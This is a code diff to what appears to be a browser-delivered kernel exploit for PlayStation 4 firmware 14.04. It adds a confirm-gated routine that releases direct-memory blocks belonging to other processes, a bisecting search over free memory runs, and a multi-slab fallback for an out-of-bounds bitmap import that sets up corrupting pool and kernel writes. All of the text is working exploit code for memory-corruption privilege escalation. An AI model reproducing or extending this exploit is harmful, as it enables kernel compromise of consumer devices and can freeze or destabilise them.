@@ -399,6 +399,143 @@
     return (z.rc === 0) && (z.blk === J);
   }
 
+  /* ---- PS4 Pro: manual foreign-DMEM release (opt-in) --------------------
+     OFF unless the page set ?model=pro&pro_dmem_manual=1 on a PS4 Pro 14.04
+     after the user accepted the on-console confirmation. Tries to make the
+     q=0x41 prime window 0x1040..0x10FF usable by releasing up to 12
+     occupied 64 KiB blocks with NO owner record for this WebProcess
+     (0xC0208004 -> rc -1 / errno 2). Those blocks may belong to another
+     process (video decoder, compositor): the video or browser can freeze
+     and the console may need a reboot. Every block is re-verified before
+     release and verified free after release; any mismatch halts before
+     pools/kernel writes. Nothing is released unless confirm() is accepted. */
+  var PRO_DMEM_MANUAL_REQUESTED = false, PRO_DMEM_MANUAL = false;
+  try {
+    var _dmemQuery = location.search || location.hash.slice(1) || "";
+    var _dmemParams = new URLSearchParams(_dmemQuery);
+    PRO_DMEM_MANUAL_REQUESTED = _dmemParams.get("pro_dmem_manual") === "1";
+    var _dmemFw = /PlayStation\s*4[\/\s]+(\d+)\.(\d{1,2})(?!\d)/i.exec(navigator.userAgent || "");
+    PRO_DMEM_MANUAL = PRO_DMEM_MANUAL_REQUESTED
+      && _dmemParams.get("model") === "pro"
+      && !!_dmemFw && _dmemFw[1] === "14" && ("0" + _dmemFw[2]).slice(-2) === "04";
+  } catch (_dmemParamErr) { }
+  if (PRO_DMEM_MANUAL_REQUESTED && !PRO_DMEM_MANUAL)
+    CK("PRO-DMEM-MANUAL-SKIP", "requires selected model=pro and browser firmware 14.04; no foreign memory touched");
+  r.pro_dmem_experiment = PRO_DMEM_MANUAL;
+  if (PRO_DMEM_MANUAL) {
+    var _manualGateBits = [];
+    for (var _mgb = 1; _mgb <= 53; _mgb++)
+      if (jFree(0x1800 * 64 + _mgb)) _manualGateBits.push(_mgb);
+    if (!_manualGateBits.length) {
+      CK("PRO-DMEM-MANUAL-SKIP", "gate qword 0x1800 has no free supported bit; no memory released");
+    } else {
+      var _manualFree = [], _manualOwnerMissing = [], _manualPrimeMax = 0;
+      for (var _mb = 0; _mb < 64; _mb++) {
+        var _block = 0x1040 + _mb;
+        _manualFree[_mb] = jFree(_block);
+        _manualOwnerMissing[_mb] = false;
+        if (_manualFree[_mb]) continue;
+        Q.u8.fill(0);
+        var _ownerPa = paOf(_block);
+        Q.dv.setUint32(0, _ownerPa.lo, true);
+        Q.dv.setUint32(4, _ownerPa.hi, true);
+        var _ownerRc = callAddr(WANT[54].addr, dfd, 0xC0208004, Q.addr).i32|0;
+        var _ownerErr = _ownerRc === 0 ? 0 : E();
+        _manualOwnerMissing[_mb] = _ownerRc === -1 && _ownerErr === 2;
+      }
+      for (var _ms = 0; _ms < 64; _ms++) {
+        var _mc = 0;
+        while (_ms + _mc < 64 && _manualFree[_ms + _mc]) _mc++;
+        if (_mc > _manualPrimeMax) _manualPrimeMax = _mc;
+      }
+      if (_manualPrimeMax >= 12) {
+        CK("PRO-DMEM-MANUAL-SKIP", "q=0x41 already has " + _manualPrimeMax
+           + " consecutive free blocks; no foreign memory touched");
+      } else {
+        var _manualBestStart = -1, _manualBestBlocks = null;
+        for (var _mstart = 0; _mstart <= 52; _mstart++) {
+          var _mrelease = [], _mok = true;
+          for (var _mi = 0; _mi < 12; _mi++) {
+            var _midx = _mstart + _mi;
+            if (_manualFree[_midx]) continue;
+            if (!_manualOwnerMissing[_midx]) { _mok = false; break; }
+            _mrelease.push(0x1040 + _midx);
+          }
+          if (_mok && _mrelease.length > 0
+              && (_manualBestBlocks === null || _mrelease.length < _manualBestBlocks.length)) {
+            _manualBestStart = _mstart;
+            _manualBestBlocks = _mrelease;
+          }
+        }
+        if (_manualBestStart < 0 || !_manualBestBlocks) {
+          CK("PRO-DMEM-MANUAL-SKIP", "no 12-block window has a safe owner-query result; no memory released");
+        } else {
+          var _manualStartBlk = 0x1040 + _manualBestStart;
+          var _manualEndBlk = _manualStartBlk + 12;
+          var _manualStartPa = paOf(_manualStartBlk), _manualEndPa = paOf(_manualEndBlk);
+          var _manualBytes = _manualBestBlocks.length * 0x10000;
+          CK("PRO-DMEM-MANUAL-READY", "candidate " + hx(_manualStartPa.hi, _manualStartPa.lo)
+             + ".." + hx(_manualEndPa.hi, _manualEndPa.lo) + "; release pages="
+             + _manualBestBlocks.length + "/12; max=768 KiB; gate bits=" + _manualGateBits.length);
+          var _manualAccepted = false;
+          try {
+            _manualAccepted = typeof window.confirm === "function" && window.confirm(
+              "EXPERIMENTAL PS4 PRO DMEM RELEASE\n\n"
+              + "Will try to release " + _manualBestBlocks.length + " x 64 KiB blocks ("
+              + Math.floor(_manualBytes / 1024) + " KiB) in " + hx(_manualStartPa.hi, _manualStartPa.lo)
+              + " .. " + hx(_manualEndPa.hi, _manualEndPa.lo) + ".\n"
+              + "They are occupied and have no record of the browser process, so they may belong "
+              + "to another process (video decoder, compositor). Video or browser may freeze and "
+              + "the console may need a reboot.\n\nConfirm to release memory. Cancel = do nothing."
+            );
+          } catch (_manualConfirmErr) { _manualAccepted = false; }
+          if (!_manualAccepted) {
+            CK("PRO-DMEM-MANUAL-CANCEL", "user cancelled; no foreign memory released");
+          } else {
+            var _manualValidated = true, _manualNowBlocks = [];
+            for (var _mv = 0; _mv < _manualBestBlocks.length; _mv++) {
+              var _mvBlk = _manualBestBlocks[_mv];
+              if (jFree(_mvBlk)) continue;
+              Q.u8.fill(0);
+              var _mvPa = paOf(_mvBlk);
+              Q.dv.setUint32(0, _mvPa.lo, true);
+              Q.dv.setUint32(4, _mvPa.hi, true);
+              var _mvRc = callAddr(WANT[54].addr, dfd, 0xC0208004, Q.addr).i32|0;
+              var _mvErr = _mvRc === 0 ? 0 : E();
+              if (_mvRc !== -1 || _mvErr !== 2) { _manualValidated = false; break; }
+              _manualNowBlocks.push(_mvBlk);
+            }
+            if (!_manualValidated || !_manualNowBlocks.length) {
+              CK("PRO-DMEM-MANUAL-HALT", "target changed during confirmation; no release attempted");
+            } else {
+              for (var _mr = 0; _mr < _manualNowBlocks.length; _mr++) {
+                var _mrBlk = _manualNowBlocks[_mr], _mrPa = paOf(_mrBlk);
+                Q.u8.fill(0);
+                Q.dv.setUint32(0, _mrPa.lo, true);
+                Q.dv.setUint32(4, _mrPa.hi, true);
+                Q.dv.setUint32(8, 0x10000, true);
+                var _releaseRc = callAddr(WANT[54].addr, dfd, 0x80108015, Q.addr).i32|0;
+                var _releaseErr = _releaseRc === 0 ? 0 : E();
+                if (_releaseRc !== 0 || !jFree(_mrBlk)) {
+                  CK("PRO-DMEM-MANUAL-HALT", "release/check failed at block " + h32(_mrBlk)
+                     + " rc=" + _releaseRc + " errno=" + _releaseErr
+                     + "; stop before pools/kernel writes; restart console before retry");
+                  r.HALTED = "manual Pro DMEM test failed; restart console before retry";
+                  callAddr(WANT[6].addr, dfd);
+                  return r;
+                }
+                CK("PRO-DMEM-MANUAL-RELEASED", "block " + h32(_mrBlk)
+                   + " address=" + hx(_mrPa.hi, _mrPa.lo) + " size=64 KiB; verified free");
+              }
+              CK("PRO-DMEM-MANUAL-DONE", _manualNowBlocks.length
+                 + " blocks verified free; continue with fresh read-only map enumeration");
+            }
+          }
+        }
+      }
+    }
+  }
+
   // ===== 0xC0208016 RETURNS THE *LARGEST* FREE RUN, NOT THE FIRST ========
   // Measured block by block, read-only, over 0xe00..0x15ff: the truth was FOUR
   // runs -- 0xea0+416, 0x1043+6, 0x104a+54, 0x12fb+517, 993 free blocks -- while
@@ -541,34 +678,93 @@
   // taken. So it is taken here, every run, and the window computed from it.
   // The structural floor stays 0x41 independently: idxA>>6 must be 0x60 or
   // the gate's own lvl1 write moves off A+0x10578.
-  var GRUN = null, Q_LO = 0x41, Q_HI = 0x4B;
-  var _gq = dq(0x00000000, 0x26, 0x00000000, 0x50, 0x10000);
-  if (_gq.rc === 0) {
-    GRUN = { lo: _gq.blk, n: _gq.nblk, hi: (_gq.blk + _gq.nblk - 1) };
-    var _qh = (((GRUN.hi - 53) >>> 6) - 0x17BF);     // worst-case bit 53
-    var _ql = (((GRUN.lo - 1) >>> 6) - 0x17BF);      // best-case bit 1
-    if (_ql > Q_LO) Q_LO = _ql;
-    Q_HI = (_qh > 0x7F) ? 0x7F : _qh;                // 0x7F: q>>6 must stay 1
+  /* EVERY gate-region free run, not just the largest: 0xC0208016 answers
+     with the LARGEST free run of a range only. Reading ONE run (pa hi
+     0x26..0x50) and deriving Q_LO..Q_HI from it failed on a PS4 Pro
+     (CUH-7200, 14.04): its low map was ["0x43+29","0x1ae0+2656"] and the
+     gate region's largest run stayed 0x60000+704, so Q_HI came out 0x4B
+     while its only usable Z qword (0x1AE0, q=0x6B) needs a gate block at
+     0x60A81..0x60AB5 -- outside the one run that was seen. The region is
+     now BISECTED like the low map, every run is kept, and a q is feasible
+     when its Jgate window touches ANY of them. Membership is still
+     confirmed live by jFree() in the gate search below. */
+  var GRUNS = [], _gguard = 0, _GWL = [[0x60000, 0x300000]];   // pa hi 0x26..0x50
+  while (_GWL.length > 0 && _gguard < 300 && GRUNS.length < 64) {
+    _gguard++;
+    var _gseg = _GWL.pop();
+    if (_gseg[1] - _gseg[0] < 1) continue;
+    var _gsA = paOf(_gseg[0]), _geA = paOf(_gseg[1]);
+    var _gq = dq(_gsA.lo, _gsA.hi, _geA.lo, _geA.hi, 0x10000);
+    if (_gq.rc !== 0 || _gq.nblk === 0) continue;
+    if (_gq.blk < _gseg[0] || (_gq.blk + _gq.nblk) > _gseg[1]) continue;
+    GRUNS.push({ lo: _gq.blk, n: _gq.nblk, hi: (_gq.blk + _gq.nblk - 1) });
+    _GWL.push([_gseg[0], _gq.blk]);
+    _GWL.push([_gq.blk + _gq.nblk, _gseg[1]]);
   }
-  r.E_gate_region = GRUN === null
-    ? { measured: false, why: "query at pa hi 0x26 failed, falling back to "
-        + "the historical 0x41..0x4B", errno: _gq.errno }
-    : { measured: true, first_free: h32(GRUN.lo), nblk: GRUN.n,
-        last_free: h32(GRUN.hi), mib: Math.floor(GRUN.n / 16),
+  GRUNS.sort(function (a, b) { return a.lo - b.lo; });
+  function inGate(J) {
+    for (var _gi = 0; _gi < GRUNS.length; _gi++)
+      if (J >= GRUNS[_gi].lo && J <= GRUNS[_gi].hi) return true;
+    return false;
+  }
+  // Extended q window (Pro fallback only): structural range 0x01..0xFFF.
+  var MAX_SLABS = 5, BLK_MAX = 0x300000;
+  var GATE_RUNS_K = {};
+  function slabOffK(k) { return ((0xA0000 * k) - 0x41040 + 1) >>> 0; }
+  function gateRunsK(k) {
+    if (GATE_RUNS_K[k]) return GATE_RUNS_K[k];
+    var off = slabOffK(k), res = [], WLk = [], guardk = 0;
+    for (var riK = 0; riK < RUNS.length; riK++) {
+      var loJ = RUNS[riK].lo + off;
+      var hiJ = RUNS[riK].lo + RUNS[riK].n + off;
+      if (loJ < 0 || hiJ <= loJ) continue;
+      if (hiJ > BLK_MAX) hiJ = BLK_MAX;
+      if (loJ >= hiJ) continue;
+      WLk.push([loJ, hiJ]);
+    }
+    while (WLk.length > 0 && guardk < 300 && res.length < 128) {
+      guardk++;
+      var sk = WLk.pop();
+      if (sk[1] - sk[0] < 1) continue;
+      var sAk = paOf(sk[0]), eAk = paOf(sk[1]);
+      var qk = dq(sAk.lo, sAk.hi, eAk.lo, eAk.hi, 0x10000);
+      if (qk.rc !== 0 || qk.nblk === 0) continue;
+      if (qk.blk < sk[0] || (qk.blk + qk.nblk) > sk[1]) continue;
+      res.push({ lo: qk.blk, n: qk.nblk, hi: qk.blk + qk.nblk - 1 });
+      WLk.push([sk[0], qk.blk]);
+      WLk.push([qk.blk + qk.nblk, sk[1]]);
+    }
+    res.sort(function (a, b) { return a.lo - b.lo; });
+    GATE_RUNS_K[k] = res;
+    r["E_gate_runs_k" + k] = { offset: h32(off), ioctls: guardk, n_runs: res.length,
+      runs: res.map(function (x) { return { blk: h32(x.lo), nblk: x.n }; }),
+      truncated: res.length >= 128 || guardk >= 300 };
+    return res;
+  }
+  function gateFreeK(k, b) {
+    var grk = gateRunsK(k);
+    for (var gik = 0; gik < grk.length; gik++)
+      if (b >= grk[gik].lo && b <= grk[gik].hi) return true;
+    return false;
+  }
+  function idxAFor(k, qq) { return ((0x2800 * k - 0x1041 + qq) >>> 0); }
+  var Q_LO = 0x41, Q_HI = 0x7F, Q_EXT_LO = 0x01, Q_EXT_HI = 0xFFF;
+  var _grTxt = [];
+  for (var _gri = 0; _gri < GRUNS.length; _gri++)
+    _grTxt.push(h32(GRUNS[_gri].lo) + "+" + GRUNS[_gri].n);
+  r.E_gate_region = GRUNS.length
+    ? { measured: true, n_runs: GRUNS.length, runs: _grTxt, ioctls: _gguard,
         Q_LO: h32(Q_LO), Q_HI: h32(Q_HI),
-        Jg_lo: h32(((0x17BF + Q_LO) * 64 + 1) >>> 0),
-        Jg_hi: h32(((0x17BF + Q_HI) * 64 + 53) >>> 0),
-        prime_window: h32(Q_LO * 64) + ".." + h32(Q_HI * 64 + 63),
-        note: "Jg = (0x17BF+q)*64 + bo + 1, bo in 0..52" };
-  CK("GATE-REGION", GRUN === null ? "NOT MEASURED, using 0x41..0x4b"
-     : ("free " + h32(GRUN.lo) + ".." + h32(GRUN.hi) + " (" + GRUN.n
-        + " blocks) => q " + h32(Q_LO) + ".." + h32(Q_HI)
-        + ", prime must be in " + h32(Q_LO * 64) + ".." + h32(Q_HI * 64 + 63)));
+        note: "Jg = (0x17BF+q)*64 + bo + 1, bo in 0..52; gate runs bisected" }
+    : { measured: false, why: "no free run at pa hi 0x26..0x50",
+        ioctls: _gguard };
+  CK("GATE-REGION", "q window " + h32(Q_LO) + ".." + h32(Q_HI)
+     + "; gate runs [" + _grTxt.join(" ") + "]");
   if (Q_HI < Q_LO) { CK("HALT", "gate region cannot host any q");
     callAddr(WANT[6].addr, dfd);
     r.HALTED = "gate region cannot host any q -- NOTHING fired"; return r; }
   var NP = 1, IDX_CEIL = 0x17BF + Q_HI, IDX_FLOOR = 0x17BF + Q_LO;
-  var q = -1, Z = -1, ORD0 = -1;
+  var q = -1, Z = -1, ORD0 = -1, SLABS = 1;
   var NEED = -1, NORD = -1, NFORGE_PLAN = -1, NDESC_PLAN = -1;
   var KMIN_FORGE = -1, KMAX_FORGE = -1, _kmaxF = -1, FB_LOG2 = -1, DESC_FB = 0;
   var _leaf0 = {}, _lv10 = {}, _lv20 = {}, NSWEEP = 0;
@@ -708,10 +904,8 @@
         // map showed why it matters: q = 0x41 with bo = 0 puts Jg at 0x60001
         // and the measured free run starts at 0x60002, so the obvious plan is
         // one block short and would have burned the reboot on f7_any_gate.
-        if (GRUN !== null) {
-          var _jgc = (((0x17BF + qc) * 64) + ((zc + 1) & 63)) >>> 0;
-          if (_jgc < GRUN.lo || _jgc > GRUN.hi) continue;
-        }
+        var _jgc = (((0x17BF + qc) * 64) + ((zc + 1) & 63)) >>> 0;
+        if (GRUNS.length && !inGate(_jgc)) continue;
         // ⭐ PROTECT THE PRIME WINDOW. Q_LO*64..Q_HI*64+63 is the ONLY place a
         // prime can live, it is ~700 blocks wide, and a fire needs 12 of them --
         // yet Fire AG spent 634 of them on V's ordinary import because the
@@ -755,6 +949,74 @@
         if (Z < 0) r.E_search.tried.push(h32(zc));
       }
     }
+    // ---- EXTENDED / PRO FALLBACK --------------------------------------
+    // Only when the primary search found nothing. Same q/bo/ORD0 rules and
+    // the same live jFree checks; adds (a) the full structural q range
+    // 0x01..0xFFF and (b) gate runs bisected per slab with k=2..5 slabs
+    // (V at A+k*0x14000, Jg = Z + 0xA0000*k - 0x41040 + 1).
+    var _fbMode = null;
+    if (Z < 0) {
+      var _fbSearch = function (qLoF, qHiF, tier, kSlab) {
+        for (var qf = qLoF; qf <= qHiF && Z < 0; qf++) {
+          var qBaseF = qf * 64;
+          for (var rf = 0; rf < RUNS.length && Z < 0; rf++) {
+            var rloF = RUNS[rf].lo, rhiF = RUNS[rf].lo + RUNS[rf].n - 1;
+            var bLoF = Math.max(0, Math.max(rloF - qBaseF, R0 - qBaseF));
+            var bHiF = Math.min(52, rhiF - 11 - qBaseF);
+            for (var bf = bLoF; bf <= bHiF && Z < 0; bf++) {
+              var zf = qBaseF + bf;
+              if (!rFree(zf, 12)) continue;
+              var jgf = (((0x2800 * kSlab - 0x1041 + qf) * 64) + bf + 1) >>> 0;
+              if (jgf >= BLK_MAX) continue;
+              if (kSlab === 1) { if (GRUNS.length && !inGate(jgf)) continue; }
+              else { if (!gateFreeK(kSlab, jgf)) continue; }
+              if (!jFree(jgf)) continue;
+              var PWLf = Q_LO * 64, PWHf = Q_HI * 64 + 63;
+              var candRawF = [];
+              for (var crf = 0; crf < RUNS.length; crf++) {
+                candRawF.push(RUNS[crf].lo);
+                if (RUNS[crf].n > NEED)
+                  candRawF.push(RUNS[crf].lo + RUNS[crf].n - NEED);
+              }
+              candRawF.push(qf * 64 + 64);
+              var candF = [], candLateF = [];
+              for (var c1f = 0; c1f < candRawF.length; c1f++) {
+                var cvf = candRawF[c1f];
+                if (cvf < 0) continue;
+                var cvsF = (cvf < R0) ? R0 : cvf;
+                if ((cvsF + NEED) <= PWLf || cvsF > PWHf) candF.push(cvf);
+                else candLateF.push(cvf);
+              }
+              for (var c2f = 0; c2f < candLateF.length; c2f++) candF.push(candLateF[c2f]);
+              for (var cif = 0; cif < candF.length && Z < 0; cif++) {
+                var o0f = candF[cif];
+                if (o0f < 0) continue;
+                if (o0f < R0) o0f = R0;
+                if (!((o0f + NEED) <= zf || o0f > (zf + 11))) continue;
+                if (!rFree(o0f, NEED)) continue;
+                r.E_search.chosen = { q: h32(qf), Z: h32(zf), bit_off: bf,
+                  ORD0: h32(o0f), Vord_end: h32(o0f + NORD - 1),
+                  Jw: h32(o0f + NORD), prime_bit: (zf + 9) & 63, oob_bit: (zf + 1) & 63,
+                  Jgate: h32(jgf), slabs: kSlab, tier: tier };
+                q = qf; Z = zf; ORD0 = o0f; _fbMode = tier; SLABS = kSlab;
+              }
+            }
+          }
+        }
+      };
+      _fbSearch(0x41, 0x7F, "q0x41-0x7f", 1);
+      if (Z < 0) _fbSearch(Q_EXT_LO, 0x40, "q0x01-0x40", 1);
+      if (Z < 0) _fbSearch(0x80, Q_EXT_HI, "q0x80-0xfff", 1);
+      if (Z < 0) {
+        for (var kF = 2; kF <= MAX_SLABS && Z < 0; kF++) {
+          gateRunsK(kF);
+          _fbSearch(0x41, 0x7F, "k" + kF + "-q0x41-0x7f", kF);
+        }
+      }
+      r.E_search.mode = _fbMode;
+      if (Z >= 0) CK("PLAN-FALLBACK", "tier=" + _fbMode + " q=" + h32(q)
+        + " Z=" + h32(Z) + " slabs=" + SLABS);
+    }
     PLANTRY.push({ nsweep: NSWEEP, spacing: h32(SPACING),
       spacing_mib: SPACING / 1048576, descstep: DESCSTEP,
       need: NEED, nord: NORD, ndesc: NDESC_PLAN, kmax: KMAX_FORGE,
@@ -776,8 +1038,9 @@
   if (liveOK) for (var fo = 0; fo < NEED && liveOK; fo++)
     if (!jFree(ORD0 + fo)) liveOK = false;
   r.E_live_free_confirm = liveOK;
-  if (!liveOK) { q = -1; Z = -1; ORD0 = -1; }
-  var idxA = Z < 0 ? -1 : (0x17BF + q) >>> 0;
+  if (!liveOK) { q = -1; Z = -1; ORD0 = -1; SLABS = 1; }
+  var idxA = Z < 0 ? -1 : idxAFor(SLABS, q);
+  var STRIDE = SLABS * 0x14000;
 
   // ===== THE GATE BLOCK IS PART OF THE PLAN, NOT AN AFTERTHOUGHT ==========
   // Fire AD halted on f7_any_gate with every other assertion green. The gate
@@ -793,7 +1056,7 @@
   r.E_gate_search = { base: null, n_tried: 0, tried: [], chosen: null };
   if (Z >= 0) {
     var Zbase = q * 64, boNow = Z - Zbase, okGate = false;
-    r.E_gate_search.base = { q: h32(q), idxA: h32(idxA), bo: boNow,
+    r.E_gate_search.base = { q: h32(q), idxA: h32(idxA), slabs: SLABS, bo: boNow,
       Jgate: h32((idxA * 64 + ((Z + 1) & 63)) >>> 0) };
     for (var gb = boNow; gb <= 52 && !okGate; gb++) {
       var zc2 = Zbase + gb;
@@ -803,7 +1066,8 @@
       if (!((ORD0 + NEED) <= zc2 || ORD0 > (zc2 + 11))) continue; // no overlap
       if (!rFree(zc2, 12)) continue;
       var jg2 = (idxA * 64 + ((zc2 + 1) & 63)) >>> 0;
-      if (GRUN !== null && (jg2 < GRUN.lo || jg2 > GRUN.hi)) continue;
+      if (SLABS === 1) { if (GRUNS.length && !inGate(jg2)) continue; }
+      else { if (!gateFreeK(SLABS, jg2)) continue; }
       var gf2 = jFree(jg2);
       r.E_gate_search.n_tried++;
       if (r.E_gate_search.tried.length < 64)
@@ -878,14 +1142,17 @@
     free_runs: runs, R0: h32(R0), run_blocks: RN,
     q: Z < 0 ? null : h32(q), Z: Z < 0 ? null : h32(Z),
     idxA: Z < 0 ? null : h32(idxA),
+    slabs: SLABS,
     q_window: h32(Q_LO) + ".." + h32(Q_HI) + " (derived: idxA>>6 == 0x60 keeps "
               + "the gate's lvl1 at A+0x10578, and q>>6 == 1 keeps V's bitmap-A "
-              + "lvl1 at qword 0x1001 bit 1 -- both as in every proven fire)",
+              + "lvl1 at qword 0x1001 bit 1 -- both as in every proven fire)"
+              + (r.E_search.mode ? ("; chosen via " + r.E_search.mode
+                 + (SLABS > 1 ? (" with V at A+" + SLABS + "*0x14000") : "")) : ""),
     search: r.E_search, live_free_confirmed: r.E_live_free_confirm,
     NEED_blocks: NEED,
     ORD0: Z < 0 ? null : h32(ORD0),
     gate_lands: Z < 0 ? null : ("A+0x" + (0x8278 + idxA*8).toString(16)
-              + " -> V+0x" + (0x8278 + idxA*8 - 0x14000).toString(16)
+              + " -> V+0x" + (0x8278 + idxA*8 - STRIDE).toString(16)
               + "  (want 0x" + (0x70 + q*8).toString(16) + ")"),
     triple: { desc: h32(DESC_W), idx: h32(IDX_W), bit: h32(BIT_W),
       lands: "V+0x" + (0x8278 + IDX_W*8).toString(16)
@@ -896,9 +1163,18 @@
       destructor_ignores_activeB: "82627dea reads only pool+0x48 and pool+0x4C" },
     pairs: PR, gates_free: gFree + "/" + NP,
     f1_window:      Z >= 0,
-    f2_island:      Z >= 0 && idxA <= IDX_CEIL && idxA >= IDX_FLOOR,
-    f2_gate_lvl1_path: Z >= 0 && (idxA >>> 6) === 0x60,
-    f2_vtree_path:     Z >= 0 && (q >>> 6) === 1,
+    f2_island:      Z >= 0 && q >= 1 && q <= 0xFFF
+                    && SLABS >= 1 && SLABS <= MAX_SLABS
+                    && idxA >= 0x17C0 && idxA < 0x40000
+                    && (0x70 + q * 8 + 8) <= 0x8070,
+    f2_gate_lvl1_path: Z >= 0
+                    && (0x8278 + (0x1000 + (idxA >>> 6)) * 8) >= 0x10480
+                    && (0x8278 + (0x1000 + (idxA >>> 6)) * 8) < 0x14000
+                    && (idxA >>> 12) < 64
+                    && (0x8278 + 0x1040 * 8) < 0x10480,
+    f2_vtree_path:  Z >= 0 && q >= 1 && q <= 0xFFF
+                    && (0x1000 + (q >>> 6)) <= 0x103F && (q >>> 6) < 64,
+    f2_proven_path: Z >= 0 && (idxA >>> 6) === 0x60 && (q >>> 6) === 1,
     f2_path_detail: Z < 0 ? null
       : ("gate lvl1 -> A+0x" + (0x8278 + (0x1000 + (idxA >>> 6)) * 8).toString(16)
          + ", gate lvl2 -> A+0x" + (0x8278 + 0x1040 * 8).toString(16)
@@ -907,7 +1183,7 @@
     f3_qword:       Z >= 0 && ((Z + 11) >>> 6) === q,
     f4_above_run:   Z >= 0 && Z >= R0,
     f5_prime_hi:    Z >= 0 && ((Z + 9) & 63) > ((Z + 7) & 63),
-    f6_gate_lands:  Z >= 0 && (0x8278 + idxA*8 - 0x14000) === (0x70 + q*8),
+    f6_gate_lands:  Z >= 0 && (0x8278 + idxA*8 - STRIDE) === (0x70 + q*8),
     f7_any_gate:    gFree > 0,
     // the old f13 demanded forged k < W's real leaf qword. W now holds no real
     // free bit at all, so the bound is purely W's object, checked three ways.
@@ -1368,18 +1644,26 @@
 
       // three pools, opened back to back, so the qcache hands out adjacent slots
       var Afd = callAddr(WANT[653].addr, 0).i32|0;
+      var gapFds = [], _gapOpenOk = true;
+      for (var dg = 0; dg < SLABS - 1; dg++) {
+        var dfd2 = callAddr(WANT[653].addr, 0).i32|0;
+        if (dfd2 < 0) { _gapOpenOk = false; break; }
+        gapFds.push(dfd2);
+      }
       var Vfd = callAddr(WANT[653].addr, 0).i32|0;
       var Wfd = callAddr(WANT[653].addr, 0).i32|0;
-      row.fds = { A: Afd, V: Vfd, W: Wfd };
+      row.fds = { A: Afd, V: Vfd, W: Wfd, gap: gapFds };
       // pushed in reverse so the teardown walks the run from the top down,
       // which frees a slab only after the slab above it is already gone.
       if (Wfd >= 0) pools.push(Wfd);
       if (Vfd >= 0) pools.push(Vfd);
+      for (var dgi = gapFds.length - 1; dgi >= 0; dgi--) pools.push(gapFds[dgi]);
       if (Afd >= 0) pools.push(Afd);
-      if (Afd < 0 || Vfd < 0 || Wfd < 0) { row.SKIP = "a pool did not open";
+      if (Afd < 0 || !_gapOpenOk || gapFds.length !== SLABS - 1 || Vfd < 0 || Wfd < 0) { row.SKIP = "a pool did not open";
         CK("PAIR-SKIP", "pair " + P.pair + " pool open failed"); rows.push(row); continue; }
       row.W_empty = cnt(Wfd);
       CK("POOLS", "pair " + P.pair + " A=" + Afd + " V=" + Vfd + " W=" + Wfd
+         + (SLABS > 1 ? (" gap=" + gapFds.length + " [" + gapFds.join(",") + "]") : "")
          + " W counters " + row.W_empty);
 
       row.prime = { blk: P.Vprime, bit: P.Vprimebit };
@@ -1428,8 +1712,8 @@
 
       CK("GATE-IMPORT", "pair " + P.pair + " OOB import H=" + P.Hgate
          + " -> A+0x" + (0x8278 + idxA*8).toString(16)
-         + " = V+0x" + (0x8278 + idxA*8 - 0x14000).toString(16)
-         + " bit " + P.M1bit);
+         + " = V+0x" + (0x8278 + idxA*8 - STRIDE).toString(16)
+         + " bit " + P.M1bit + (SLABS > 1 ? (" slabs=" + SLABS) : ""));
       row.gate_oob = imp(Afd, P._Jgate, 1);
       row.A_cnt_after_gate = cnt(Afd);
       if (row.gate_oob.rc !== 0) { row.SKIP = "gate import failed";
@@ -1450,7 +1734,7 @@
         CK("PAIR-SKIP", "pair " + P.pair + " V mmap failed"); rows.push(row); continue; }
       CK("V-654", "pair " + P.pair + " about to 654 V at " + vm.raw
          + " len 0x" + (NORD * 0x10000).toString(16)
-         + " -- this consumes the planted bit if V is at A+0x14000");
+         + " -- this consumes the planted bit if V is at A+0x" + STRIDE.toString(16));
       row.V.map654 = callAddr(WANT[654].addr, vm.va, NORD * 0x10000,
                               3, PROT, 0).i32|0;
       if (row.V.map654 !== 0) row.V.errno654 = E();
@@ -1479,15 +1763,17 @@
       CK("GATE-VERDICT", "pair " + P.pair + " lanes " + (hl.length ? hl.join("/") : "none")
          + " GATE=" + row.GATE);
       rows.push(row);
-      if (row.GATE) WIN = { i: ii, Afd: Afd, Vfd: Vfd, Wfd: Wfd,
+      if (row.GATE) WIN = { i: ii, Afd: Afd, Vfd: Vfd, Wfd: Wfd, Gap: gapFds,
                             Ava: am.va, Vva: vm.va };
     }
     out.F_pairs = rows;
     out.F_GATE = WIN === null ? null : { pair: PR[WIN.i].pair,
-      close_order: PR[WIN.i].close_order, fds: { A: WIN.Afd, V: WIN.Vfd, W: WIN.Wfd },
+      close_order: PR[WIN.i].close_order, slabs: SLABS,
+      fds: { A: WIN.Afd, V: WIN.Vfd, W: WIN.Wfd, gap: WIN.Gap || [] },
       Ava: hx(WIN.Ava.hi, WIN.Ava.lo), Vva: hx(WIN.Vva.hi, WIN.Vva.lo) };
     out.F_reading = WIN === null
-      ? "no pair reached GATE: neither polarity put V at A+0x14000. Nothing "
+      ? "no pair reached GATE: neither polarity put V at A+0x"
+        + STRIDE.toString(16) + ". Nothing "
       + "beyond the one-bit plants was written, and no 826289E0 was driven."
       : "GATE PASSED on pair " + PR[WIN.i].pair + " (" + PR[WIN.i].close_order
       + " close). [V+0x138] is the page A maps at Ava+0, so 826289E0 now takes "
@@ -1571,6 +1857,7 @@
     // ===================== THE TRIPLE PROBE ==========================
     if (WIN !== null) {
       keep.push(WIN.Afd); keep.push(WIN.Vfd); keep.push(WIN.Wfd);
+      for (var kgp = 0; kgp < (WIN.Gap ? WIN.Gap.length : 0); kgp++) keep.push(WIN.Gap[kgp]);
       var TP = { desc: h32(DESC_W),
         aim: "V+0x" + (0x8278 + IDX_W*8).toString(16) + " = W+0x50, bit 63 "
            + "= bit 31 of activeB; the destructor never reads activeB",
